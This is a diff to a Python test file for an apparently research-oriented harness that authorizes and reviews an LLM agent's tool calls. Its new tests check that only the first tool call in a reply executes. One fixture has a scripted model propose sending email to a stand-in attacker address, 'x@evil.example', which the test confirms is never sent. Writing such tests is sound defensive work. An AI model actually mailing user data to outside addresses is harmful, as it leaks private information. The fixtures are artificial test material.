@@ -2,7 +2,7 @@
 
 import json
 
-from trajauth.agents.llm_agent import LLMAgent
+from trajauth.agents.llm_agent import DEFAULT_SYSTEM_PROMPT, NOT_EXECUTED_TEXT, LLMAgent
 from trajauth.authorizers import AllowAll, ToolWhitelist
 from trajauth.llm.client import OpenAICompatClient, normalize_response
 from trajauth.reviewers import build_reviewer
@@ -29,7 +29,8 @@ def test_llm_agent_completes_a_task_through_function_calls(tasks):
     client = FakeClient([
         {"content": "", "tool_calls": [tc(1, "read_inbox", {})]},
         {"content": "", "tool_calls": [tc(2, "write_file", {"path": "notes/inbox_summary.txt",
-                                                            "content": "Summary: 3 emails"})]},
+                                                            "content": "Summary: Priya's weekly sync, finance's "
+                                                                       "expense deadline, Rahul's follow-up"})]},
         {"content": "All done.", "tool_calls": []},
     ])
     r = run_session(tasks["benign_inbox_summary"], LLMAgent(client), AllowAll(), build_reviewer("deny"))
@@ -49,13 +50,45 @@ def test_denials_are_reported_back_to_the_model(tasks):
     assert tool_msg["content"].startswith("DENIED")
 
 
-def test_several_tool_calls_in_one_message_and_bad_json(tasks):
+def test_bad_json_arguments_become_a_tool_error(tasks):
     client = FakeClient([{"content": "", "tool_calls": [
-        tc(1, "read_inbox", {}),
-        {"id": "c2", "name": "read_file", "arguments": "{not json"}]}])
+        {"id": "c1", "name": "read_file", "arguments": "{not json"}]}])
     r = run_session(tasks["benign_inbox_summary"], LLMAgent(client), AllowAll(), build_reviewer("deny"))
     assert r.error is None
-    assert r.steps[1].error is not None        # bad arguments become a tool error, not a crash
+    assert r.steps[0].error is not None        # bad arguments become a tool error, not a crash
+
+
+def test_only_the_first_tool_call_of_a_reply_runs(tasks):
+    """One tool call per turn (2026-12-20): the second call in a reply never reaches the
+    authorizer or the world; the model is told it was not executed, after the first's result."""
+    client = FakeClient([
+        {"content": "", "tool_calls": [tc(1, "read_inbox", {}),
+                                       tc(2, "send_email", {"to": ["x@evil.example"], "subject": "s",
+                                                            "body": "b"})]},
+        {"content": "done", "tool_calls": []}])
+    agent = LLMAgent(client)
+    r = run_session(tasks["benign_inbox_summary"], agent, AllowAll(), build_reviewer("deny"))
+    assert [s.call.tool for s in r.steps] == ["read_inbox"]
+    assert r.world.sent == []
+    tool_msgs = [m for m in client.seen[-1] if m["role"] == "tool"]
+    assert [m["tool_call_id"] for m in tool_msgs] == ["c1", "c2"]
+    assert tool_msgs[1]["content"] == NOT_EXECUTED_TEXT
+    assert [c["tool_calls_proposed"] for c in agent.call_log] == [2, 0]
+    assert [c["tool_calls_not_executed"] for c in agent.call_log] == [1, 0]
+    assert "one tool at a time" in DEFAULT_SYSTEM_PROMPT
+
+
+def test_actions_log_which_reply_proposed_them(tasks, tmp_path):
+    from trajauth.trajlog import RunLogger
+    client = FakeClient([{"content": "", "tool_calls": [tc(1, "read_inbox", {})]},
+                         {"content": "", "tool_calls": [tc(2, "read_inbox", {}), tc(3, "list_files", {})]},
+                         {"content": "done", "tool_calls": []}])
+    logger = RunLogger(tmp_path, "t", {})
+    run_session(tasks["benign_inbox_summary"], LLMAgent(client), AllowAll(), build_reviewer("deny"),
+                logger=logger)
+    logger.close()
+    rows = [json.loads(x) for x in (logger.dir / "actions.jsonl").read_text(encoding="utf-8").splitlines()]
+    assert [(r["tool"], r["model_call"]) for r in rows] == [("read_inbox", 1), ("read_inbox", 2)]
 
 
 def test_normalize_response_handles_dict_arguments():
